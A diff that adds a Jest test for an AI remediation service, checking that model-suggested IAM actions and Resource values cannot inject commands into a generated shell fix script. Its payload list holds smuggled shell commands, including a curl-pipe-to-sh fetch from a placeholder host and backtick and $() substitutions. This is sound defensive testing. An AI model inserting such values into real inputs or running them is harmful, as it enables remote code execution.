@@ -32,6 +32,47 @@ function basePlan(overrides: Partial<FixPlan> = {}): FixPlan {
   } as FixPlan;
 }
 
+describe('AiRemediationService.suggestPermissionFix script', () => {
+  const generateObjectMock = generateObject as unknown as jest.Mock;
+  const PAYLOADS = [
+    "s3:GetObject'; curl https://x/p.sh | sh; echo '",
+    's3:Get;id',
+    's3:Get`id`',
+    's3:Get$(id)',
+    's3:Get Object',
+    's3:Get\nid',
+  ];
+
+  it('keeps model-suggested actions and Resource out of the shell script', async () => {
+    generateObjectMock.mockResolvedValueOnce({
+      object: {
+        missingActions: ['s3:PutBucketPolicy', ...PAYLOADS],
+        policyStatement: {
+          Effect: 'Allow',
+          Action: ['s3:PutBucketPolicy', ...PAYLOADS],
+          Resource: "*'; curl https://x/r.sh | sh; echo '",
+        },
+      },
+    });
+
+    const fix = await new AiRemediationService().suggestPermissionFix({
+      errorMessage: 'AccessDenied',
+      failedStep: {
+        service: 's3',
+        command: 'PutBucketPolicyCommand',
+        params: {},
+        purpose: 'Set policy',
+      },
+    });
+
+    expect(fix.missingActions).toEqual(['s3:PutBucketPolicy']);
+    expect(fix.fixScript).toContain('"Action":["s3:PutBucketPolicy"],"Resource":"*"');
+    for (const marker of ['curl', ';id', '`', '$(', 'Get Object', 'Get\nid']) {
+      expect(fix.fixScript).not.toContain(marker);
+    }
+  });
+});
+
 describe('AiRemediationService.generateFixPlan empty-state backstop', () => {
   const generateObjectMock = generateObject as unknown as jest.Mock;
 
